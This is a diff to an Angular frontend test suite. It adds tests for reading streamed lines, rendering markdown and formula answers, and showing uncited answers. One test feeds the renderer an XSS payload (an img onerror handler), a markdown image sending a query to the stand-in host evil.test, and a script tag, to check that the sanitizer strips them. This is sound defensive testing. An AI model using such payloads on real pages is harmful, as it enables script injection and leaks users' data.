@@ -2,8 +2,10 @@ import { provideHttpClient } from '@angular/common/http';
 import { HttpTestingController, provideHttpClientTesting } from '@angular/common/http/testing';
 import { Component } from '@angular/core';
 import { TestBed } from '@angular/core/testing';
-import { Api } from './core/api';
+import { Api, readLines } from './core/api';
 import { live } from './core/live';
+import { Answer } from './shared/answer';
+import { renderAnswer } from './shared/answer-text';
 import { NameDialog } from './shared/dialog';
 import { Pipeline } from './shared/pipeline';
 
@@ -25,7 +27,7 @@ describe('frontend', () => {
     http = TestBed.inject(HttpTestingController);
   });
 
-  it('never shows a stage that is not built as measured or done', async () => {
+  it('never shows a stage without a measurement as done', async () => {
     const fixture = TestBed.createComponent(Pipeline);
     fixture.componentRef.setInput('steps', [
       { stage: 'extract', status: 'done', duration_ms: 12.4, detail: '3 pages' },
@@ -37,7 +39,7 @@ describe('frontend', () => {
     );
     expect(stages[0]).toContain('12 ms');
     expect(stages[1]).toContain('running');
-    expect(stages.slice(2).every((text) => text.includes('Phase 2'))).toBe(true);
+    expect(stages.slice(2).every((text) => text.includes('not run'))).toBe(true);
   });
 
   it('shows the reason the backend gives when a request fails', async () => {
@@ -83,5 +85,50 @@ describe('frontend', () => {
     await fixture.whenStable();
     fixture.nativeElement.querySelector('button[type=submit]').click();
     expect(saved).toEqual(['Week 1']);
+  });
+
+  it('joins streamed lines that arrive in pieces, also inside a character', async () => {
+    const bytes = new TextEncoder().encode('{"a":"é"}\n{"b":2}\n{"c":3}');
+    const cut = bytes.indexOf(0xc3) + 1; // é is two bytes: 0xC3 0xA9
+    const stream = new ReadableStream({
+      start(controller) {
+        controller.enqueue(bytes.slice(0, cut));
+        controller.enqueue(bytes.slice(cut, cut + 6));
+        controller.enqueue(bytes.slice(cut + 6));
+        controller.close();
+      },
+    });
+    const lines: string[] = [];
+    await readLines(new Response(stream), (line) => lines.push(line));
+    expect(lines).toEqual(['{"a":"é"}', '{"b":2}', '{"c":3}']);
+  });
+
+  it('renders formulas and citations, and leaves vectors alone', () => {
+    const html = renderAnswer('**Loss** $a_1*b_1$ for [1, 2, 2] costs $5 and $10 [S2][S3].');
+    expect(html).toContain('<strong>Loss</strong>');
+    expect(html).toContain('class="katex"');
+    expect(html).toContain('[1, 2, 2] costs $5 and $10');
+    expect(html.match(/data-source="\d"/g)).toEqual(['data-source="2"', 'data-source="3"']);
+  });
+
+  it('never lets an answer load, link to or run anything', () => {
+    const html = renderAnswer(
+      '<img src=x onerror=alert(1)> ![secret](https://evil.test/?q=1) [click](https://evil.test) <script>x</script>',
+    );
+    const page = document.createElement('div');
+    page.innerHTML = html;
+    expect(page.querySelectorAll('img, a, script').length).toBe(0);
+    expect(page.textContent).toContain('click');
+  });
+
+  it('keeps found passages apart from the answer and marks an unsupported one', async () => {
+    const fixture = TestBed.createComponent(Answer);
+    fixture.componentRef.setInput('message', {
+      ...{ id: 1, role: 'assistant', content: 'Because.', created_at: '', status: 'uncited' },
+      ...{ provider: 'demo', model: null, steps: [], calls: [], sources: [] },
+    });
+    await fixture.whenStable();
+    expect(fixture.nativeElement.textContent).toContain('treat it as unchecked');
+    expect(fixture.nativeElement.textContent).toContain('Demo answer, copied sentences');
   });
 });
